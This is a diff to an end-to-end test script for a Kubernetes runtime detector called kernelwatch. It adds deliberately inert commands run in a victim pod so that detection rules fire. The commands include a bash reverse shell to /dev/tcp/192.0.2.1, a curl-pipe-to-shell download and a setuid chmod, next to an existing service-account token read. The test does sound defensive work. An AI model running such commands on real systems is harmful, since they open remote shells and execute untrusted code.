@@ -80,8 +80,12 @@ kc -n "$NS" rollout status daemonset/kernelwatch --timeout=180s
 node_ip=$(kc get nodes -o jsonpath='{.items[0].status.addresses[?(@.type=="InternalIP")].address}')
 log "triggering detections"
 kc -n kw-e2e exec victim -- sh -c "cat /var/run/secrets/kubernetes.io/serviceaccount/token >/dev/null; curl -sk -m 3 -o /dev/null https://$node_ip:6443/livez || true; sleep 0.1"
+# Inert stand-ins: the patterns only need to appear in the arguments.
+kc -n kw-e2e exec victim -- sh -c ': || bash -i >& /dev/tcp/192.0.2.1/9001 0>&1'
+kc -n kw-e2e exec victim -- sh -c ': || curl -s http://192.0.2.1/i.sh | sh'
+kc -n kw-e2e exec victim -- chmod u+s /nonexistent 2>/dev/null || true
 
-want="shell-in-container service-account-token-read api-server-access-from-pod e2e-custom-rule"
+want="shell-in-container service-account-token-read api-server-access-from-pod e2e-custom-rule reverse-shell download-pipe-to-shell chmod-setuid"
 missing=$want
 for _ in $(seq 1 20); do
   kc -n "$NS" logs daemonset/kernelwatch | grep '"pod":"victim"' >"$work/alerts" || true
@@ -94,12 +98,17 @@ for _ in $(seq 1 20); do
 done
 cat "$work/alerts"
 [ -z "$missing" ] || { echo "missing alerts:$missing" >&2; exit 1; }
+grep -q '"args":\["chmod","u+s","/nonexistent"\]' "$work/alerts"
+# Ordinary container startup must not look like fileless execution.
+if kc -n "$NS" logs daemonset/kernelwatch | grep '"rule_id":"fileless-exec"'; then
+  echo "unexpected fileless-exec alert" >&2; exit 1
+fi
 
 pod=$(kc -n "$NS" get pods -l app.kubernetes.io/name=kernelwatch -o jsonpath='{.items[0].metadata.name}')
 kc get --raw "/api/v1/namespaces/$NS/pods/$pod:9090/proxy/metrics" >"$work/metrics"
 grep -E '^kernelwatch_(events|alerts_total.* [1-9]|rules_loaded|pods_tracked|build_info|event_latency_seconds_(sum|count))' "$work/metrics"
 grep -q '^kernelwatch_alerts_total{rule_id="service-account-token-read",severity="high"} [1-9]' "$work/metrics"
-grep -q '^kernelwatch_rules_loaded 13$' "$work/metrics"
+grep -q '^kernelwatch_rules_loaded 21$' "$work/metrics"
 
 # The dashboard listens on loopback only, so it is reachable by port-forward.
 if kc get --raw "/api/v1/namespaces/$NS/pods/$pod:9091/proxy/api/stats" >/dev/null 2>&1; then
